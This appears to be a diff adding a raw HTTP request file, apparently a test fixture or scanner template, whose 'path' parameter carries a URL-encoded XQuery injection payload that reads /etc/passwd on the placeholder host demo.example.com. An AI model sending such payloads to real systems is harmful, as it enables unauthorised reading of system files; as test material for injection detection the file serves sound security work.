@@ -1,0 +1,4 @@
+GET /a?path=for%0a$u%0ain%0adoc('/etc/passwd')%0areturn%0a$u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
